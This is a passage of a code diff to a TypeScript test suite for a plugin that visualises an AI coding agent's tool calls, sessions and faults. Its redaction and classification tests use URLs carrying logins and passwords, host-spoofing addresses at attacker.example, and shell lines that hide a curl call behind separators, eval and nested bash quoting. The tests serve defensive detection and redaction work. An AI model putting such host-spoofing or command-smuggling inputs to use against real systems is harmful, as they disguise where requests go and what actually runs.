@@ -1,13 +1,17 @@
-import { expect, mock, test } from 'claude-code/testing'
+import { expect, mock } from 'claude-code/testing'
 import type { TestBody } from 'claude-code/testing'
 
+import { test } from '../tests/kit'
 import type { Board } from '../types'
 import type { Entry } from '../types'
 import { paintBraille, rowsOf, sumsFit } from './braille'
 import { COLOR_NAMES, STATIONS, TRAIL_FADE_MS, TRAIL_HOLD_MS, classify, clean, describeNow, drawMap, firstLine, foldRows, formatMs, formatTokens, keepNewest, memoryIds, nowParts, routeOf, setupFrom, shortModel, stopOf, taskNotice, taskOf } from './map'
-import { folderKey, idOf, newId, pathInOldKey } from './board'
+import { FOLDERS_KEPT, folderKey, keepModel, lastModelIn, markInOldKey, modelsOf } from './models'
+import { idOf, newId } from './board'
 import { afterClose, isOff, openUnlessOff, setOff } from './closed'
 import type { Told } from './closed'
+import { stepStatus } from './ended'
+import { listRoom } from './pane'
 import { hasGlyph } from './raster'
 import { parseMap } from './scene'
 import { stringsFor } from './text'
@@ -389,9 +393,10 @@ test('what follows an @ in a path, a query or an address with no host never reac
   // An unknown word before the colon may be a login: it is not shown, and neither is what follows.
   expect(label('alice:private@host.example/x')).toBe('')
   expect(label('thing:a@private')).toBe('')
-  // What was read as a host before still is.
+  // A name with a dot and nothing else before the path is a host.
   expect(label('https://example.com/users/@private')).toBe('example.com')
-  expect(label('https://user:word@host.example/users/@private')).toBe('host.example')
+  // With a login before it, the first `@` may as well stand in a password.
+  expect(label('https://user:word@host.example/users/@private')).toBe('https')
   expect(label('localhost:3000/users/x')).toBe('localhost:3000')
   expect(label('example.com:8080')).toBe('example.com:8080')
   expect(label('https:/a.example/x')).toBe('a.example')
@@ -804,7 +809,8 @@ test('the model\'s name is kept cleaned, as it is drawn: nothing but plain text 
   })
   await $.session.start({ cwd: '/w', surface: 'desktop', isInteractive: true })
   for await (const _ of $.turn.step({ turnId: 't1', index: 0, model: `claude\u0007-x\n${'y'.repeat(200)}`, messageCount: 1 } as never)) void _
-  const stored = String(kept.get(`model:${folderKey('/w')}`))
+  const stored = String(modelsOf(kept.get('lastModels')).get(folderKey('/w')))
+  expect(JSON.stringify(kept.get('lastModels'))).toContain(JSON.stringify(stored))
   expect(stored.length).toBeLessThanOrEqual(60)
   expect(/[\u0000-\u001f]/.test(stored)).toBe(false)
   expect(stored.startsWith('claude')).toBe(true)
@@ -830,18 +836,23 @@ test('a folder\'s mark stands for its path: sixteen hex digits, the same for the
   expect(new Set(paths.map(folderKey)).size).toBe(paths.length)
   // The two halves are two sums, not one written twice.
   for (const path of paths) expect(folderKey(path).slice(0, 8)).not.toBe(folderKey(path).slice(8))
-  expect(pathInOldKey(`model:${home}`)).toBe(home)
-  expect(pathInOldKey(`model:${folderKey(home)}`)).toBeUndefined()
-  for (const other of ['mapZoom', 'paneMin', 'offSessions', 'model']) expect(pathInOldKey(other)).toBeUndefined()
+  // An earlier version's key holds the path or the mark, and stands for the same folder either way.
+  expect(markInOldKey(`model:${home}`)).toBe(folderKey(home))
+  expect(markInOldKey(`model:${folderKey(home)}`)).toBe(folderKey(home))
+  for (const other of ['mapZoom', 'paneMin', 'offSessions', 'lastModels', 'model']) expect(markInOldKey(other)).toBeUndefined()
 })
 
-test('no folder\'s path stays in the store: what an earlier version kept under a path is moved to the folder\'s mark, for every folder', { options: OWN }, async ($, on) => {
+test('no folder\'s path stays in the store: what earlier versions kept, a key a folder, is moved to one list of marks', { options: OWN }, async ($, on) => {
   const kept = fakeStore(on as never)
   const here = '/Users/someone/work/secret-project'
   const there = '/Users/someone/other'
   kept.set(`model:${here}`, 'claude-opus-5-5')
   kept.set(`model:${there}`, `claude\u0007-x\n${'y'.repeat(200)}`)
   kept.set('model:/Users/someone/third', { not: 'a name' })
+  // From 0.16.0 on the key held the mark; where a folder has both, the mark's is the newer.
+  kept.set(`model:${folderKey('/x')}`, 'claude-haiku-5-5')
+  kept.set('model:/both', 'claude-opus-5-5')
+  kept.set(`model:${folderKey('/both')}`, 'claude-sonnet-5-6')
   kept.set('mapZoom', 0.75)
   kept.set('paneMin', true)
   kept.set('offSessions', ['s1'])
@@ -854,12 +865,17 @@ test('no folder\'s path stays in the store: what an earlier version kept under a
 
   expect([...kept.keys()].filter(key => /[/\\]/.test(key))).toEqual([])
   expect([...kept.keys()].some(key => key.includes('someone'))).toBe(false)
-  expect(kept.get(`model:${folderKey(here)}`)).toBe('claude-opus-5-5')
-  const other = String(kept.get(`model:${folderKey(there)}`))
+  expect([...kept.keys()].filter(key => key.startsWith('model:'))).toEqual([])
+  const models = modelsOf(kept.get('lastModels'))
+  // In the order they were made, so that the newest are the last to be forgotten.
+  expect([...models.keys()]).toEqual([here, there, '/x', '/both'].map(folderKey))
+  expect(models.get(folderKey(here))).toBe('claude-opus-5-5')
+  expect(models.get(folderKey('/both'))).toBe('claude-sonnet-5-6')
+  const other = String(models.get(folderKey(there)))
   expect(other.length).toBeLessThanOrEqual(60)
   expect(/[\u0000-\u001f]/.test(other)).toBe(false)
   // What was no name is dropped with its key, and the rest of the store is as it was.
-  expect(kept.has(`model:${folderKey('/Users/someone/third')}`)).toBe(false)
+  expect(models.has(folderKey('/Users/someone/third'))).toBe(false)
   expect(kept.get('mapZoom')).toBe(0.75)
   expect(kept.get('paneMin')).toBe(true)
   expect(kept.get('offSessions')).toEqual(['s1'])
@@ -869,7 +885,8 @@ test('no folder\'s path stays in the store: what an earlier version kept under a
   const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
   expect((await ui.find({ type: 'Text', text: /→/ }))?.text).toContain('opus 5.5 → fable 5.2')
   await ui.unmount()
-  expect(kept.get(`model:${folderKey(here)}`)).toBe('claude-fable-5-2')
+  // The folder just used is the newest of the list.
+  expect([...modelsOf(kept.get('lastModels'))].at(-1)).toEqual([folderKey(here), 'claude-fable-5-2'])
 })
 
 test('a store that cannot be listed still gives the last model, from the mark or from the path an earlier version used', { options: OWN }, async ($, on) => {
@@ -887,7 +904,44 @@ test('a store that cannot be listed still gives the last model, from the mark or
   const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
   expect((await ui.find({ type: 'Text', text: /→/ }))?.text).toContain('opus 5.5 → fable 5.2')
   await ui.unmount()
-  expect(kept.get(`model:${folderKey('/w')}`)).toBe('claude-fable-5-2')
+  expect(kept.get('lastModels')).toEqual([[folderKey('/w'), 'claude-fable-5-2']])
+})
+
+test('the last models are held to two hundred folders, the one not used for the longest forgotten first', async ($, on) => {
+  const kept = fakeStore(on as never)
+  let writes = 0
+  const put = kept.set.bind(kept)
+  Object.defineProperty(kept, 'set', { value: (key: string, value: unknown) => (writes++, put(key, value)) })
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('session.start', (_, e) => ({ cwd: e.cwd }))
+  on('turn.step', async function* () {
+    return { turnId: 't1', index: 0, answer: '', toolUses: [] } as never
+  })
+  // What 0.16.3 left behind on a machine of many worktrees: a key for each, in the order they were made.
+  for (let i = 0; i < 350; i++) kept.set(`model:${folderKey(`/tree/${i}`)}`, 'claude-opus-5-5')
+  kept.set('lastModels', [[folderKey('/known'), 'claude-opus-5-5'], 'no pair', [folderKey('/odd')], ['/a/path', 'claude-opus-5-5'], [folderKey('/odd'), 7]])
+  const session = async (cwd: string, steps: number): Promise<void> => {
+    await $.session.start({ cwd, surface: 'desktop', isInteractive: true })
+    for (let i = 0; i < steps; i++) for await (const _ of $.turn.step(stepOn('claude-opus-5-5'))) void _
+  }
+  await session('/tree/300', 1)
+  const marks = (): string[] => [...modelsOf(kept.get('lastModels')).keys()]
+  expect([...kept.keys()]).toEqual(['lastModels'])
+  expect(marks().length).toBe(FOLDERS_KEPT)
+  // The newest of the old ones found room; the folder this version knew kept its place; the one used now is the last.
+  expect(marks()[0]).toBe(folderKey('/tree/151'))
+  expect(marks().slice(-2)).toEqual([folderKey('/known'), folderKey('/tree/300')])
+  // Once kept, a step writes nothing more.
+  const before = writes
+  for (let i = 0; i < 5; i++) for await (const _ of $.turn.step(stepOn('claude-opus-5-5'))) void _
+  expect(writes).toBe(before)
+  // A new folder takes the place of the one not used for the longest.
+  await keepModel(storeOf(kept), '/new', 'claude-opus-5-5')
+  expect(marks().length).toBe(FOLDERS_KEPT)
+  expect(marks().includes(folderKey('/tree/151'))).toBe(false)
+  expect(marks().at(-1)).toBe(folderKey('/new'))
+  expect(await lastModelIn(storeOf(kept), '/tree/300')).toBe('claude-opus-5-5')
+  expect(await lastModelIn(storeOf(kept), '/tree/2')).toBeUndefined()
 })
 
 test('what an earlier version stored is declined', { options: OWN }, async ($, on) => {
@@ -935,7 +989,8 @@ test('a broken board never stops a model step', async ($, on) => {
   expect(seen).toEqual([{ kind: 'text', index: 0, text: 'дошло' }])
 })
 
-test('the end of a turn settles a call that never reported back', { options: OWN }, async ($, on) => {
+// A stream left running makes the kit wait at every call after it: the time allowed here, and in the four like it, is for that.
+test('the end of a turn settles a call that never reported back', { options: OWN, timeoutMs: 30_000 }, async ($, on) => {
   on('clock.now', () => ({ value: 1_000_000 }))
   on('turn.complete', () => ({ text: '' }))
   on('turn.step', async function* () {
@@ -1215,10 +1270,41 @@ test('with no description a shell line is named by its command and by nothing it
   }
 })
 
+test('no piece of a login or a password reaches a label, whatever marks stand in it and in whatever order', () => {
+  const labels = (url: string) => [classify('WebFetch', { url }, SETUP).label, classify('mcp__Claude_Browser__navigate', { url }, SETUP).label]
+  const only = (url: string, label: string) => expect([url, ...labels(url)]).toEqual([url, label, label])
+  // An `@` before the first mark that could end the host, and one after it: two readings, and neither is shown.
+  only('https://user:p@ss/word@host.example/x', 'https')
+  only('https://admin:pa@55w0rd?x@db.example.com/', 'https')
+  only('https://alice@corp.com:123456/7@api.example/x', 'https')
+  only('https://tok@n/abc@github.com/x', 'https')
+  only('https://[::1]@word/x@host.example/', 'https')
+  // A word with no dot before an `@` further on is more often a login than a host.
+  only('https://tok3n/abc@github.com/x', 'https')
+  // One reading alone: the host is shown, as before.
+  only('https://user:p@ss@host.example/x', 'host.example')
+  only('https://git@github.com/o/r', 'github.com')
+  only('https://localhost/x', 'localhost')
+  // Every login and every password of up to five parts, with each mark that means something in an address.
+  const marks = ['@', '/', '?', '#', '\\', ':']
+  let made = 0
+  const tried = (secret: string, parts: number): void => {
+    for (const login of [secret, `user:${secret}`]) {
+      made++
+      const url = `https://${login}@host.example/x`
+      for (const label of labels(url)) if (label !== 'https' && label !== 'host.example') throw new Error(`${url} is labelled ${label}`)
+    }
+    if (parts < 5) for (const mark of marks) for (const word of ['', 'word']) tried(`${secret}${mark}${word}`, parts + 1)
+  }
+  tried('word', 1)
+  expect(made).toBe(2 * (1 + 12 + 12 ** 2 + 12 ** 3 + 12 ** 4))
+})
+
 test('a backslash ends the host, as a browser reads the address', () => {
   expect(classify('WebFetch', { url: 'https://attacker.example\\@github.com/x' }, STRANGER).label).toBe('attacker.example')
   expect(classify('WebFetch', { url: 'https://github.com\\@attacker.example/x' }, STRANGER).label).toBe('github.com')
-  expect(classify('WebFetch', { url: 'https://user:pw@host.com\\x@other.example' }, STRANGER).label).toBe('host.com')
+  expect(classify('WebFetch', { url: 'https://user:pw@host.com\\x' }, STRANGER).label).toBe('host.com')
+  expect(classify('WebFetch', { url: 'https://user:pw@host.com\\x@other.example' }, STRANGER).label).toBe('https')
   expect(classify('mcp__Claude_Browser__navigate', { url: 'https://attacker.example\\@github.com/' }, STRANGER).label).toBe('attacker.example')
 })
 
@@ -1459,6 +1545,35 @@ test('a message that only looks like a task\'s notification is a message: it clo
   expect(await running()).toBe(false)
 })
 
+test('a notification pasted before other messages closes no task when its turn comes, however many were sent after it', { options: OWN }, async ($, on) => {
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  on('prompt.submit', (_, e) => ({ text: e.text }) as never)
+  on('tool.call', () => ({ result: { stdout: '', stderr: '', interrupted: false, backgroundTaskId: 'b9' } }) as never)
+  let kept: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((kept = e.value?.value ?? kept), next(e))) as never)
+  await $.tool.call({ tool: 'Bash', command: 'sleep 600', description: 'Ждать сборку', run_in_background: true })
+  const status = (): string | undefined => kept.entries.find(e => e.task === 'b9')?.status
+  const messages = (): number => kept.entries.filter(e => e.station === 'you').length
+  const typed = (text: string): Promise<unknown> => $.prompt.submit({ text, origin: { kind: 'composer' } } as never)
+  let turns = 0
+  const starts = (text: string): Promise<unknown> => $.turn.start({ text, turnId: `t${++turns}` } as never)
+
+  // Sent while a turn runs, each waits for its own: a notice out of a log, a word, the notice again, and one for another task.
+  for (const text of [NOTICE('b9', 'failed'), 'and this?', NOTICE('b9', 'failed'), NOTICE('other', 'completed')]) await typed(text)
+  for (const text of [NOTICE('b9', 'failed'), 'and this?', NOTICE('b9', 'failed'), NOTICE('other', 'completed')]) await starts(text)
+  expect(status()).toBe('run')
+  expect(messages()).toBe(4)
+
+  // One delivered into the running turn starts none of its own. The task's real word closes the row all the same, and
+  // the turn it starts is no message.
+  await typed(NOTICE('b9', 'failed'))
+  await $.prompt.submit({ text: NOTICE('b9', 'failed'), origin: { kind: 'task-notification' } } as never)
+  expect(status()).toBe('err')
+  await starts(NOTICE('b9', 'failed'))
+  expect(messages()).toBe(4)
+})
+
 test('a prompt that says nothing of where it comes from is a message too: a notification pasted into it closes no task', { options: OWN }, async ($, on) => {
   on('clock.now', () => ({ value: 1_000_000 }))
   on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
@@ -1584,7 +1699,7 @@ test('the time stays on a row\'s first line, a moment holds a dash, and the answ
   on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
   await $.turn.start({ text: 'привет', turnId: 't1' } as never)
   clock += 42_000
-  await $.turn.complete({ answer: '', durationMs: 1, isAborted: false, turnId: 't1', reason: 'answer' } as never)
+  await $.turn.complete({ answer: '', durationMs: 42_000, isAborted: false, turnId: 't1', reason: 'answer' } as never)
 
   const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
   expect(await ui.find({ type: 'Text', text: /^42([.,]0)? с$/ })).toBeDefined()
@@ -1604,6 +1719,10 @@ test('the line of now names the model once: not at its right while a model step 
   expect(nowParts({ ...board, entries: [step, call] }, t).meter).toBe('8% · opus 5.5')
   expect(stringsFor('ru').idle).toBe('Ожидание')
 })
+
+/** An engine with a store alone, for the functions that take one. */
+const storeOf = (kept: Map<string, unknown>): never =>
+  ({ store: { get: async (key: string) => kept.get(key), set: async (key: string, value: unknown) => void kept.set(key, value), delete: async (key: string) => void kept.delete(key), keys: async () => [...kept.keys()] } }) as never
 
 /** The plugin's store, kept in memory as the engine keeps it in a file. */
 function fakeStore(on: (pattern: never, hook: never) => void): Map<string, unknown> {
@@ -1702,7 +1821,7 @@ async function stepOfSubagent($: any): Promise<void> {
   await $.turn.step({ ...stepOn('claude-haiku-5-5'), turnId: 't2', agentId: 'a1' } as never)[Symbol.asyncIterator]().next()
 }
 
-test('with subagentNames a subagent\'s step says which subagent it is, by its description and nothing else of the spawn', { options: { subagentNames: true } }, async ($, on) => {
+test('with subagentNames a subagent\'s step says which subagent it is, by its description and nothing else of the spawn', { options: { subagentNames: true }, timeoutMs: 30_000 }, async ($, on) => {
   beneathAStep(on)
   let arrived: unknown
   on('agent.spawn', ((_: unknown, e: unknown) => ((arrived = e), { model: 'claude-haiku-5-5', agentId: 'a1' })) as never)
@@ -1719,7 +1838,7 @@ test('with subagentNames a subagent\'s step says which subagent it is, by its de
   await ui.unmount()
 })
 
-test('without subagentNames a subagent\'s step says only that it is one', async ($, on) => {
+test('without subagentNames a subagent\'s step says only that it is one', { timeoutMs: 30_000 }, async ($, on) => {
   beneathAStep(on)
   on('agent.spawn', () => ({ model: 'claude-haiku-5-5', agentId: 'a1' }) as never)
   await $.agent.spawn(SPAWN as never)
@@ -1731,7 +1850,7 @@ test('without subagentNames a subagent\'s step says only that it is one', async 
   await ui.unmount()
 })
 
-test('with subagentNames a refused spawn comes back as it was written, and a subagent nobody named is a subagent', { options: { subagentNames: true } }, async ($, on) => {
+test('with subagentNames a refused spawn comes back as it was written, and a subagent nobody named is a subagent', { options: { subagentNames: true }, timeoutMs: 30_000 }, async ($, on) => {
   beneathAStep(on)
   on('agent.spawn', () => ({ deny: 'not now' }) as never)
   expect(await $.agent.spawn(SPAWN as never)).toEqual({ deny: 'not now' } as never)
@@ -2757,6 +2876,72 @@ test('logRows fill keeps 16 rows outside the desktop\'s docked pane', { options:
   }
 })
 
+// A terminal pane with a map above the list: the map's rows, the list's rows, and the counts' line.
+const underMap = async ($: Parameters<TestBody>[0], type: 'Raster' | 'Image', bodyRows: number, bodyColumns = 60) => {
+  const ui = await $.ui.mount({ ...PANE, surface: 'terminal', props: { ...PANE.props, bodyColumns, scroll: { offset: 0, bodyRows } } })
+  const map = await ui.find({ type })
+  const rows = await ui.findAll({ type: 'Text', text: /^[·●✕◆] / })
+  await ui.unmount()
+  return { mapRows: map === undefined ? undefined : Number(map.props.rows), rows }
+}
+
+test('under the braille map a terminal list folds to the rows the pane has left, the running call last (#184)', { options: { terminalView: 'braille' } }, async ($, on) => {
+  on('ui.blit', () => ({ value: {} }))
+  await crowd($, on)
+  for (const bodyRows of [25, 26, 28, 29, 30, 34, 38]) {
+    const { mapRows, rows } = await underMap($, 'Raster', bodyRows)
+    expect(mapRows).toBe(Math.min(21, bodyRows - 8))
+    // The map, the line of now, the counts and the list fill the pane and are no taller.
+    expect(rows.length).toBe(bodyRows - (mapRows ?? 0) - 2)
+    expect(rows.length).toBeLessThan(16)
+    // The newest call first; the call still running holds the last row, as it does at 16.
+    expect(numberOf(rows[0] ?? {})).toBe(69)
+    expect(rows[rows.length - 1]?.text).toMatch(/^● .*Wait for the build/)
+  }
+  // From 39 rows the list is whole, as it has always been.
+  for (const bodyRows of [39, 40, 60]) expect((await underMap($, 'Raster', bodyRows)).rows.length).toBe(16)
+})
+
+test('under the picture a terminal list folds to the rows the pane has left (#184)', { options: { terminalView: 'picture' } }, async ($, on) => {
+  on('ui.blit', () => ({ value: {} }))
+  await crowd($, on)
+  let folded = 0
+  for (let bodyRows = 8; bodyRows <= 44; bodyRows += 3) {
+    const { mapRows, rows } = await underMap($, 'Image', bodyRows)
+    // A pane too short for the picture has none, and the list is whole, as before.
+    if (mapRows === undefined) {
+      expect(rows.length).toBe(16)
+      continue
+    }
+    expect(mapRows + 2 + rows.length).toBeLessThanOrEqual(bodyRows)
+    expect(rows.length).toBeGreaterThan(0)
+    expect(rows[rows.length - 1]?.text).toMatch(/^● .*Wait for the build/)
+    if (rows.length < 16) folded++
+  }
+  expect(folded).toBeGreaterThan(4)
+  expect((await underMap($, 'Image', 90)).rows.length).toBe(16)
+})
+
+test('a terminal with no map keeps its 16 rows in a short pane, as before', async ($, on) => {
+  await crowd($, on)
+  for (const view of ['Raster', 'Image'] as const) {
+    const { mapRows, rows } = await underMap($, view, 25)
+    expect(mapRows).toBeUndefined()
+    expect(rows.length).toBe(16)
+  }
+})
+
+test('listRoom leaves the map, the line of now and the counts, and stays between one row and 16', () => {
+  expect(listRoom(25, 17, 60, 'Files 35 · Shell 36')).toBe(6)
+  expect(listRoom(38, 21, 60, 'Files 35 · Shell 36')).toBe(15)
+  expect(listRoom(39, 21, 60, 'Files 35 · Shell 36')).toBe(16)
+  expect(listRoom(90, 21, 60, 'Files 35 · Shell 36')).toBe(16)
+  // Counts longer than the pane is wide take their rows from the list.
+  expect(listRoom(38, 21, 50, 'x'.repeat(120))).toBe(13)
+  expect(listRoom(10, 21, 60, '')).toBe(1)
+  expect(listRoom(Number.NaN, 21, 60, '')).toBe(16)
+})
+
 test('foldRows marks a running call kept past the end as held, and no other row', () => {
   const after = Array.from({ length: 20 }, (_, i) => entry(i % 2 === 0 ? 'files' : 'shell', 100 + i))
   const running = entry('shell', 1, { status: 'run', endedAt: undefined, label: 'Run the long build' })
@@ -2793,6 +2978,326 @@ test('a task id in the answer of a tool that starts no background task leaves no
   expect(entries.some(e => e.task === `sk-ant-hunter2-${n - 1}`)).toBe(true)
 })
 
+test('a call the main loop waits for stays on the map until it ends, however many rows came after it', { timeoutMs: 60_000 }, async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  let last: unknown
+  on('state.set' as never, ((_: unknown, e: unknown, next: (e: unknown) => unknown) => ((last = e), next(e))) as never)
+  const board = (): Board | undefined => (last as { value?: { value?: Board } } | undefined)?.value?.value
+  let answer: (result: unknown) => void = () => undefined
+  const answered = new Promise(resolve => (answer = resolve))
+  on('tool.call', ((_: unknown, e: { tool: string }) => (e.tool === 'Agent' ? answered : { result: {} })) as never)
+  // A subagent the main loop waits for: its answer comes only when its work is done, and no task's id comes before it.
+  const waiting = $.tool.call({ tool: 'Agent', description: 'Review the change', prompt: 'x' } as never) as Promise<unknown>
+  for (let i = 0; i < 200; i++) await $.tool.call({ tool: 'Read', file_path: `/a/b/${i}.ts`, agentId: 'a1' } as never)
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect(await ui.find({ type: 'Text', text: /^● Agents +Review the change/ })).toBeDefined()
+  await ui.unmount()
+  expect(board()?.entries.length ?? 0).toBeLessThanOrEqual(81)
+  // It fails in the end, and the map says so: its row closes as failed, and its station keeps the mark.
+  answer({ result: {}, isError: true })
+  await waiting
+  expect(board()?.entries.find(e => e.station === 'agents')?.status).toBe('err')
+  expect(board()?.faults).toEqual({ agents: 1 })
+})
+
+test('the answer\'s row says how long its turn took, after a long turn as after a short one', { timeoutMs: 60_000 }, async ($, on) => {
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  on('turn.complete', () => ({ text: '' }))
+  on('tool.call', () => ({ result: {} }) as never)
+  const turn = async (text: string, calls: number, durationMs: unknown): Promise<void> => {
+    await $.turn.start({ text, turnId: 't1' } as never)
+    for (let i = 0; i < calls; i++) await $.tool.call({ tool: 'Read', file_path: `/a/b/${i}.ts` } as never)
+    await $.turn.complete({ answer: '', durationMs, isAborted: false, turnId: 't1', reason: 'answer' } as never)
+  }
+  await turn('go', 1, 3_400)
+  await turn('go on', 100, 200_000)
+  // A turn that a background task's notification began has no message before it, and a length all the same.
+  await turn('<task-notification><task-id>b1</task-id><status>completed</status></task-notification>', 1, 61_000)
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  for (const length of [/^3 min 20 s$/, /^1 min 1 s$/]) expect(await ui.find({ type: 'Text', text: length })).toBeDefined()
+  await ui.unmount()
+  await turn('and a short one', 1, 3_400)
+  const after = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect(await after.find({ type: 'Text', text: /^3\.4 s$/ })).toBeDefined()
+  await after.unmount()
+})
+
+test('a model request that failed, or that the model refused, is red on Model until the next message; one answered is not', async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  let board: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((board = e.value?.value ?? board), next(e))) as never)
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  let ended: Record<string, unknown> = {}
+  on('turn.step', async function* (_, e) {
+    return { turnId: e.turnId, index: e.index, answer: '', toolUses: [], usage: null, ...ended } as never
+  })
+  const step = async (how: Record<string, unknown>, agentId?: string): Promise<string | undefined> => {
+    ended = how
+    for await (const _ of $.turn.step({ ...STEP, ...(agentId !== undefined ? { agentId } : {}) } as never)) void _
+    return board.entries.at(-1)?.status
+  }
+  // An answer, a call, and a step another mod answered itself, for which no request was made and so no reason given.
+  expect(await step({ stopReason: 'end_turn', answer: 'done' })).toBe('ok')
+  expect(await step({ stopReason: 'tool_use', toolUses: [{ id: 'x', name: 'Read', input: {} }] })).toBe('ok')
+  expect(await step({ stopReason: null, answer: 'kept from before' })).toBe('ok')
+  expect(board.faults ?? {}).toEqual({})
+  // The engine gives a failed request back as a result with no reason and nothing in it, not as an exception.
+  expect(await step({ stopReason: null })).toBe('err')
+  expect(await step({ stopReason: 'refusal', answer: 'I cannot help with that' })).toBe('block')
+  expect(await step({ stopReason: null }, 'a1')).toBe('err')
+  expect(board.faults).toEqual({ model: 3 })
+  await $.turn.start({ text: 'again', turnId: 't2' } as never)
+  expect(board.faults).toEqual({})
+  // The same result when the person interrupted the request: the abort signal tells it from a failure.
+  expect(stepStatus({ stopReason: null, answer: '', toolUses: [] }, true)).toBe('ok')
+  expect(stepStatus({ stopReason: null, answer: '', toolUses: [] }, false)).toBe('err')
+})
+
+test('a background subagent whose loop failed leaves the red dot on Agents; one that finished or was stopped does not', async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  on('turn.complete', () => ({ text: '' }))
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  let board: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((board = e.value?.value ?? board), next(e))) as never)
+  let id = ''
+  on('tool.call', () => ({ result: { status: 'async_launched', agentId: id } }) as never)
+  const run = async (reason: string): Promise<string | undefined> => {
+    id = `a-${reason}`
+    await $.tool.call({ tool: 'Agent', description: reason, prompt: 'x', run_in_background: true } as never)
+    expect(board.entries.find(e => e.task === id)?.status).toBe('run')
+    await $.turn.complete({ answer: '', durationMs: 1, isAborted: reason === 'aborted', turnId: 't2', reason, agentId: id } as never)
+    return board.entries.find(e => e.task === id)?.status
+  }
+  expect(await run('answer')).toBe('ok')
+  expect(await run('aborted')).toBe('ok')
+  expect(board.faults ?? {}).toEqual({})
+  expect(await run('error')).toBe('err')
+  expect(await run('refusal')).toBe('err')
+  expect(board.faults).toEqual({ agents: 2 })
+  // The engine's own report comes after and counts nothing twice.
+  await $.turn.start({ text: '<task-notification><task-id>a-error</task-id><status>failed</status></task-notification>', turnId: 't3' } as never)
+  expect(board.faults).toEqual({ agents: 2 })
+})
+
+test('a turn that ended in an error or in a refusal does not say that the answer is ready', async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  on('turn.complete', () => ({ text: '' }))
+  let board: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((board = e.value?.value ?? board), next(e))) as never)
+  const row = async (reason: string): Promise<unknown[]> => {
+    await $.turn.complete({ answer: '', durationMs: 4000, isAborted: reason === 'aborted', turnId: 't1', reason } as never)
+    const last = board.entries.at(-1)
+    return [last?.station, last?.label, last?.status, last?.mark, last?.turnMs]
+  }
+  expect(await row('answer')).toEqual(['you', 'answer ready', 'ok', 'done', 4000])
+  expect(await row('aborted')).toEqual(['you', 'turn interrupted', 'err', undefined, undefined])
+  expect(await row('error')).toEqual(['you', 'turn failed', 'err', undefined, undefined])
+  expect(await row('refusal')).toEqual(['you', 'the model refused', 'block', undefined, undefined])
+  // The fault is counted once, on Model, where the request failed: the turn's own row adds none.
+  expect(board.faults ?? {}).toEqual({})
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect((await ui.find({ type: 'Text', text: /turn failed/ }))?.text).toContain('✕')
+  await ui.unmount()
+})
+
+test('a compaction that failed is red on Model, and its error goes on to the engine', async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  let board: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((board = e.value?.value ?? board), next(e))) as never)
+  let isBroken = false
+  on('session.compact', () => {
+    if (isBroken) throw new Error('summarization produced empty response')
+    return { skip: 'test' } as never
+  })
+  const compact = (): Promise<unknown> => $.session.compact({ trigger: 'manual', messages: [{ role: 'user', text: 'kept', toolUses: [] }] } as never)
+  await compact()
+  expect(board.entries.at(-1)?.status).toBe('ok')
+  isBroken = true
+  // The kit puts words of its own on what a stand-in throws; that it goes on is what counts here.
+  await expect(compact()).rejects.toThrow()
+  expect(board.entries.at(-1)?.status).toBe('err')
+  expect(board.faults).toEqual({ model: 1 })
+})
+
+/** The ways a text is written as one word of the shell; bash and zsh both give the text back from each. */
+const QUOTED: readonly ((text: string) => string)[] = [
+  text => `'${text.replaceAll("'", "'\\''")}'`,
+  text => `"${text.replace(/["\\$`]/g, '\\$&')}"`,
+  text => `$'${text.replace(/['\\]/g, '\\$&').replaceAll('\n', '\\n')}'`,
+  text => text.replace(/[^\w./:-]/g, c => (c === '\n' ? "$'\\n'" : `\\${c}`)),
+  text => [...text].map((c, i) => (c === "'" ? `"'"` : i % 7 < 3 && !/["\\$`]/.test(c) ? `"${c}"` : `'${c}'`)).join(''),
+]
+
+test('a line handed to a shell as one word is read as the shell reads that word, however it is quoted', { timeoutMs: 30_000 }, () => {
+  const station = (command: string): string => classify('Bash', { command }, STRANGER).station
+  const lines = [
+    "grep 'a b' f; curl https://x.io",
+    "find . -name '*.txt' | head; curl https://x.io",
+    'cat "a b"\ncurl https://x.io',
+    "grep '; curl https://x.io' f",
+    'grep "a \\" b" f | sort',
+    "cat 'a b' c",
+    'make test',
+  ]
+  expect(lines.map(station)).toEqual(['web', 'web', 'web', 'files', 'files', 'files', 'shell'])
+  for (const line of lines) {
+    for (const outer of QUOTED) {
+      for (const shell of ['bash -c', 'sudo sh -ce', 'eval']) {
+        const once = `${shell} ${outer(line)}`
+        expect([once, station(once)]).toEqual([once, station(line)])
+        // One shell inside another: the line is quoted twice.
+        for (const inner of QUOTED) {
+          const twice = `${shell} ${outer(`bash -c ${inner(line)}`)}`
+          expect([twice, station(twice)]).toEqual([twice, station(line)])
+        }
+      }
+    }
+  }
